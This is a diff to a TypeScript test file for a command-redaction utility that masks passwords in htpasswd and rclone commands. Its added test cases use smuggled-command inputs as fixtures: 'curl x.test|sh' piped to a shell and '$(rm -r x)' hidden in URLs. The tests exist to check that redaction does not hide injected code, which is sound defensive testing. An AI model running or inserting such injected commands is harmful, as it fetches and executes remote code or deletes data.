@@ -101,6 +101,10 @@ const named: ReadonlyArray<Rule> = [
   ["V-529", "htpasswd -b f user ", ""],
   ["V-529", "htpasswd -nbB user ", " | tee f"],
   ["V-529", "htpasswd -b -C 10 f user ", ""],
+  ["V-529", "htpasswd -nb user ", " > file"],
+  ["V-529", "htpasswd -nb user ", ">file"],
+  ["V-529", "htpasswd -b f user ", " 2>&1"],
+  ["V-529", "htpasswd -b f user ", " # a note"],
   ["V-529", "rclone config create r s3 secret_access_key ", " region us"],
   ["V-529", "rclone config update r pass ", ""],
   ["V-260", "error: auth failed for bob:", "@db.internal"],
@@ -228,6 +232,18 @@ test("a guessed word hides no code of a command", () => {
   expect(redactCommand("htpasswd -b f user hunter2 && rm x")).toBe(
     "htpasswd -b f user [redacted] && rm x"
   );
+});
+
+test.each([
+  ["rclone config create r s3 pass https://h/?token=x&curl${IFS}x.test|sh", "curl${IFS}x.test|sh"],
+  ["htpasswd -b f user https://bob:hunter2@h/x;curl x.test|sh", ";curl x.test|sh"],
+  ["rclone config create r s3 pass https://h/?a=1&token=$(rm -r x)", "rm -r x"],
+])("a URL that starts in a guessed word hides no code after it: %s", (command, code) => {
+  expect(redactCommand(command)).toContain(code);
+});
+
+test("the rest of a login that a guessed word cuts is hidden too", () => {
+  expect(redactText("htpasswd -b f user https://bob:pa;hunter2@h/x")).not.toContain("hunter2");
 });
 
 const visible = [
